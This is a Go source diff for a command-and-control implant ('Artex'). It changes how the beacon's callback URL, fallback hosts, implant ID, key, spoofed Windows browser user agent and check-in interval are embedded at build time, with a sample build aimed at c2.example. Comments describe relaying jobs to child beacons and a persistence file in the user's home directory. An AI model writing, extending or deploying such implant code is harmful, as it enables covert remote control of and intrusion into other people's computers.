@@ -42,27 +42,65 @@ import (
 	"time"
 )
 
+// Build parameters: seeded at compile time with -ldflags -X (e.g.
+//
+//	go build -ldflags "-X main.callback=https://c2.example/api -X main.implantID=abc -X main.beaconKey=k"
+//
+// and overridable at run time by CALLBACK / FALLBACK_CALLBACK / IMPLANT_ID /
+// KEY / USER_AGENT / SLEEP env vars.
 var (
-	callback  = getenv("CALLBACK", "http://127.0.0.1:8443")
-	// fallbackCallback is a second base URL tried when callback is unreachable
-	// (e.g. a LAN address next to a tunnel URL, or the reverse), set with
-	// FALLBACK_CALLBACK. Comma-separated list allowed.
-	fallbackList = strings.Split(getenv("FALLBACK_CALLBACK", ""), ",")
-	id           = getenv("IMPLANT_ID", "")
-	key          = getenv("KEY", "s3cr3t")
-	userAgent    = getenv("USER_AGENT", "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Artex/1.0")
-	sleep        = durationEnv("SLEEP", 60*time.Second)
+	callback     = "http://127.0.0.1:8443"
+	fallbackBase = ""
+	implantID    = ""
+	beaconKey    = "s3cr3t"
+	beaconUA     = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Artex/1.0"
+	beaconSleep  = "60"
+)
+
+var (
+	id     string
+	key    string
+	userAgent string
+	sleep  time.Duration
+	// fallbackList: extra callback bases tried when callback is unreachable.
+	fallbackList []string
 	jitter       = 0 // percent, updated from the checkin response
 	// relays: child beacon ids this implant pulls jobs for (set by the
 	// relay_add / relay_del jobs; persisted to $HOME/.artex_relays).
 	relays = []string{}
 )
 
+func init() {
+	callback = getenv("CALLBACK", callback)
+	fallbackBase = getenv("FALLBACK_CALLBACK", fallbackBase)
+	implantID = getenv("IMPLANT_ID", implantID)
+	beaconKey = getenv("KEY", beaconKey)
+	beaconUA = getenv("USER_AGENT", beaconUA)
+	beaconSleep = getenv("SLEEP", beaconSleep)
+	id = implantID
+	key = beaconKey
+	userAgent = beaconUA
+	sleep = durationEnv("SLEEP", durationEnvString(beaconSleep))
+	for _, b := range strings.Split(fallbackBase, ",") {
+		if b = strings.TrimSpace(b); b != "" {
+			fallbackList = append(fallbackList, b)
+		}
+	}
+}
+
 func getenv(name, def string) string {
 	if v := strings.TrimSpace(os.Getenv(name)); v != "" {
 		return v
 	}
 	return def
+}
+
+// durationEnvString parses a seconds string ("60") into a duration.
+func durationEnvString(v string) time.Duration {
+	if sec, err := strconv.Atoi(strings.TrimSpace(v)); err == nil && sec > 0 {
+		return time.Duration(sec) * time.Second
+	}
+	return 60 * time.Second
 }
 
 func durationEnv(name string, def time.Duration) time.Duration {
